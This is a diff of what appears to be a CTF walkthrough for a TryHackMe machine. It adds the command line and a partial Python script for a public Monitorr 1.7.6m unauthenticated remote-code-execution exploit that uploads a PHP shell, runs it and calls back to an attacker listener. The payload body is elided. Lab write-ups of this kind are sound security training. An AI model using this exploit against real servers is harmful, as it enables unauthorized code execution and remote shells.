@@ -215,11 +215,53 @@ python3 48980.py
 ```text
 specify params in format: python 48980.py target_url lhost lport
 ```
+```bash
+python3 48980.py https://monitorr.robyns-petshop.thm/ 192.168.132.225 443
+```
 
 ![Exploit Syntax](screenshots/step2_syntax.png)
 *Figure 2: Checking required command-line arguments for `48980.py`*
 
 ---
+
+### Modifying the Exploit Script (`48980.py`)
+
+Before running the exploit against the target, the script (`48980.py`) was inspected and configured using `nano`:
+
+* **Vulnerability:** Monitorr `1.7.6m` Unauthenticated Remote Code Execution (RCE)
+* **Upload Endpoint:** `/assets/php/upload.php`
+* **Execution Path:** `/assets/data/usrimg/she_ll.php`
+* **Proxy Configuration:** Routed through local Burp Suite proxy (`http://127.0.0.1:8080`) for traffic inspection and debugging.
+
+```python
+# Software Link: https://github.com/Monitorr/Monitorr
+# Version: 1.7.6m
+# Tested on: Ubuntu 19
+
+import requests
+import os
+import sys
+
+if len (sys.argv) != 4:
+    print ("specify params in format: python " + sys.argv[0] + " target_url lhost lport")
+else:
+    url = sys.argv[1] + "/assets/php/upload.php"
+    headers = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:82.0) Gecko/20100101 Firefox/82.0"}
+    # ... payload data ...
+      burp = {"http": "http://127.0.0.1:8080", "https": "http://127.0.0.1:8080"}
+
+    requests.post(url, headers=headers, data=data, proxies=burp, verify=False)
+
+    print ("A shell script should be uploaded. Now we try to execute it")
+    url = sys.argv[1] + "/assets/data/usrimg/she_ll.php"
+    headers = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:82.0) Gecko/20100101 Firefox/82.0"}
+    requests.get(url, headers=headers, proxies=burp, verify=False)
+
+```
+
+![Exploit Script Configuration](assets/images/exploit-script-nano.png)
+*Figure: Inspecting `48980.py` in `nano` with Burp Suite proxy enabled.*
+
 
 ### 2.5. Exploit Code Review
 Inspecting `48980.py` using `nano` revealed how the exploit operates:
